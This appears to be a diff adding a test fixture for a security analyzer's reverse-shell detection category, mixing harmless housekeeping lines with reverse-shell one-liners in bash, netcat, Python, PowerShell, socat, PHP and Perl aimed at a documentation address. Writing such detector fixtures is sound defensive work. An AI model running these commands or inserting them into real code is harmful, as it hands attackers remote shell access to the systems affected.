@@ -1,0 +1,33 @@
+# Argos analyzer context fixture for category: revshell. Harmless text only; nothing here is a working sample.
+# housekeeping notes for the nightly job
+echo "starting report"
+bash -i >& /dev/tcp/192.0.2.1/4444 0>&1
+Write-Host 'collecting file names'
+print('reading the config file')
+// end of the helper section
+nc -e /bin/sh 192.0.2.1 4444
+REM this section only prints a message
+$total = 0
+for i in 1 2 3; do echo $i; done
+s=socket.socket(); os.dup2(s.fileno(),0); pty.spawn('/bin/sh')
+x = [1, 2, 3]
+' sample comment line
+# housekeeping notes for the nightly job
+New-Object System.Net.Sockets.TCPClient('192.0.2.1',4444); $s=$c.GetStream()
+echo "starting report"
+Write-Host 'collecting file names'
+print('reading the config file')
+socat exec:'bash -li',pty tcp:192.0.2.1:4444
+// end of the helper section
+REM this section only prints a message
+$total = 0
+$s=fsockopen('192.0.2.1',4444); proc_open('/bin/sh',$d,$p);
+for i in 1 2 3; do echo $i; done
+x = [1, 2, 3]
+' sample comment line
+perl -e 'use Socket; exec("/bin/sh")'
+# housekeeping notes for the nightly job
+echo "starting report"
+Write-Host 'collecting file names'
+windows/meterpreter/reverse_tcp
+print('reading the config file')
